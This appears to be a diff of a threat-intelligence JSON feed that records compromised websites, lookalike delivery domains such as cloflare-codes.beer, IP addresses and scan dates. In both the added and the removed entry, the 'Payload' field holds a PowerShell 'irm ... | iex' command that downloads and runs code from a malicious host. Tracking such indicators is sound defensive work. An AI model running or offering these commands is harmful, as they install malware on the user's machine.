@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "service998.remont-holodilnik-pralka.space",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/ac1692b11f08b680"
+    ],
+    "IP": [
+      "31.97.184.200"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/ac1692b11f08b680"
+    ],
+    "ReportId": "cmxfkd33j01bn0omlqyiauz29",
+    "ScannedAt": "2026-12-09T03:23:42.489000+00:00"
+  },
+  {
     "UrlDomain": "designsister.com.au",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -11004,24 +11023,5 @@
     ],
     "ReportId": "cmx1axp5l09zu0omlgg924jx0",
     "ScannedAt": "2026-11-29T03:51:01.577000+00:00"
-  },
-  {
-    "UrlDomain": "technology-links.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
-    ],
-    "IP": [
-      "101.50.107.196"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
-    ],
-    "ReportId": "cmx19np7909le0omlvh9m4rbm",
-    "ScannedAt": "2026-11-29T03:15:15.477000+00:00"
   }
 ]
